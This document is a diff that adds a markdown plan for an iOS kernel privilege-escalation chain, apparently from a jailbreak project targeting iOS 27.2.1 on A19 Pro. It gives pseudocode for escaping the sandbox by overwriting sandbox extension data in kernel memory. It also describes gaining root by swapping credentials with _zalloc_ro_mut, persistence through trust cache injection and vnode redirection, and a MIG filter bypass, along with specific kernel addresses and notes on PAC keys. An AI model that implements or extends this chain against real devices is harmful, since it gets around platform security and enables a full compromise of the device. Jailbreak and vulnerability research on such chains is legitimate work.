@@ -1,0 +1,158 @@
+# Privilege Escalation Plan — lara-f2 on iOS 27.2.1 / A19 Pro
+
+Complete escalation chain from app sandbox → root + unsandbox.
+
+## Available Primitives (after v4 fix)
+
+| Primitive | Method | MTE-safe? |
+|-----------|--------|-----------|
+| kread64 | Socket carrier (PTOV socketpair) | Yes |
+| kwrite64 | Socket carrier (PTOV socketpair) | Yes (tag-preserving) |
+| kcall | Exception port + JOP disable | Yes (no ANE after carrier) |
+| Proc walk | allproc list via kread | Yes |
+
+## Phase 1: Sandbox Escape (data-only, no kcall)
+
+### 1a. Resolve our sandbox chain
+```
+our_proc (from gCtx.proc)
+  → proc_ro: kread64(proc + off_proc_p_proc_ro)
+    → ucred: kread64(proc_ro + off_proc_ro_p_ucred)
+      → normalize with krw_norm_ptr (strip PAC, preserve MTE tag)
+      → cr_label: kread64(ucred + 0x78)
+        → sandbox: kread64(label + off_label_l_perpolicy_sandbox)
+          → ext_set: kread64(sandbox + 0x10)
+```
+
+### 1b. Patch extension paths
+For each of 16 ext_set buckets:
+```
+header = kread64(ext_set + bucket*8)
+while header && is_kptr(header):
+    ext = kread64(header + 0x08)
+    data_addr = kread64(ext + 0x40)
+    data_len = kread64(ext + 0x48)
+    
+    if is_kptr(data_addr) && data_len > 0:
+        // Overwrite path with "/" (unconstrained)
+        kwrite8(data_addr, '/');
+        kwrite8(data_addr + 1, 0);
+    
+    // Also rewrite class to read-write
+    class_ptr = kread64(header + 0x10)
+    if is_kptr(class_ptr):
+        kwritebuf(class_ptr, "com.apple.app-sandbox.read-write\0")
+    
+    header = kread64(header + 0x00)  // next
+```
+
+### 1c. Fill empty slots
+Copy the first valid header pointer to all empty ext_set slots.
+
+### 1d. Verify
+```
+int fd = open("/var/mobile/.sbx_test", O_WRONLY|O_CREAT, 0644);
+if (fd >= 0) { close(fd); unlink("/var/mobile/.sbx_test"); }
+```
+
+## Phase 2: Root Escalation (requires kcall)
+
+### Option A: _zalloc_ro_mut kcall (PREFERRED)
+
+Requires: kcall, _zalloc_ro_mut VA, ZONE_ID_PROC_RO
+
+```
+1. Resolve runtime zone_id for proc_ro zone:
+   - kread TPIDR_EL1-relative zone array
+   - Walk zone descriptors, match zone name "proc_ro"
+   - Record zone_id
+
+2. Find kernel_task ucred:
+   - Walk allproc to find pid 0 (kernel_task)
+   - kread: kernel_proc → proc_ro → ucred
+
+3. kcall: _zalloc_ro_mut(
+     zone_id,           // ZONE_ID_PROC_RO
+     our_proc_ro,       // element pointer
+     off_proc_ro_p_ucred, // offset within element
+     ZRO_ATOMIC,        // atomic pointer replacement
+     &kernel_ucred,     // new value (pointer to kernel ucred)
+     8                  // size
+   )
+
+4. Verify: getuid() == 0
+```
+
+**Zone ID resolution at runtime**: The zone metadata array is accessible via
+per-CPU data at TPIDR_EL1 + offset. Walk the array to find the zone whose
+name pointer matches "proc_ro".
+
+### Option B: Credential borrow from launchd
+
+Similar to Option A but uses launchd's ucred (pid 1) instead of kernel_task's.
+Advantage: launchd ucred has uid 0 + proper entitlements.
+
+### Option C: Stack model race (UNRELIABLE)
+
+Based on Dopamine PR #1101:
+1. Worker thread loops setuid(getuid())
+2. Race the kauth_cred_alloc stack model
+3. Overwrite uid fields before zalloc_ro_mut commits
+
+**Problems**: Offset-dependent, unreliable, rejected by Dopamine maintainer.
+
+## Phase 3: Persistence (requires kcall + root)
+
+### 3a. launchd RemoteCall
+Via RemoteCall synthetic worker into launchd:
+1. Call sandbox_extension_issue_mach for control/RW ports
+2. Consume tokens in exploit process
+
+### 3b. Trust cache (future)
+If _load_trust_cache address is resolved:
+1. Build trust cache blob with our binary's CDHash
+2. kcall to inject into runtime trust cache
+3. Binary is now "trusted" by TXM
+
+### 3c. rootvnode access
+1. Resolve rootvnode symbol (from profile: gProfileExtra.rootvnode + slide)
+2. kread rootvnode → vnode chain
+3. Walk namecache to target vnodes
+4. Redirect folder vnodes via v_data swap (W0lfSword technique)
+
+## Phase 4: MIG Filter Bypass (iOS 27+)
+
+From DarkSword analysis:
+1. Dedicated thread holds sandbox evaluation lock in kernel memory
+2. Scan thread stacks for sandbox evaluation function
+3. Overwrite return value to allow
+4. Release lock
+
+## Implementation Order
+
+1. **v4 IPA test**: Verify pipe count zeroing + ANE release works (no panic)
+2. **RemoteCall test**: Verify exception port kcall works on MTE hardware
+3. **Sandbox escape**: Implement Phase 1 (data-only, no kcall)
+4. **Zone ID resolution**: Build runtime zone_id finder
+5. **Root escalation**: Implement Phase 2 Option A (_zalloc_ro_mut kcall)
+6. **Persistence**: Implement Phase 3
+
+## Key Addresses (27.2.1 / 24B156)
+
+| Symbol | Candidate VA | Method |
+|--------|-------------|--------|
+| PAC validator | 0xfffffe000adb3a40 | Confirmed in kernelcache |
+| _zalloc_ro_mut | 0xfffffe000ac97da8 | Pattern match (TPIDR+AUTDA+STZG) |
+| panic | 0xfffffe000adadf00 | Called from _zalloc_ro_mut |
+| Kernel __TEXT_EXEC | 0xfffffe000ab94000 | From segment map |
+
+All addresses are pre-slide. Add KASLR slide (gCtx.slide) for runtime VAs.
+
+## PAC Key Derivation (from ios26-kernel-research)
+
+If PAC forgery needed (backup for JOP-disable hardening):
+- B-keys derived from rop_pid at thread+0x1C0:
+  - APIBKeyLo = rop_pid, APIBKeyHi = rop_pid+1
+  - APDBKeyLo = rop_pid+2, APDBKeyHi = rop_pid+3
+- A-keys from KernelKey registers with jop_pid at thread+0x1C8
+- Apple uses custom PAC cipher (not QARMA) — extracted keys may not forge directly
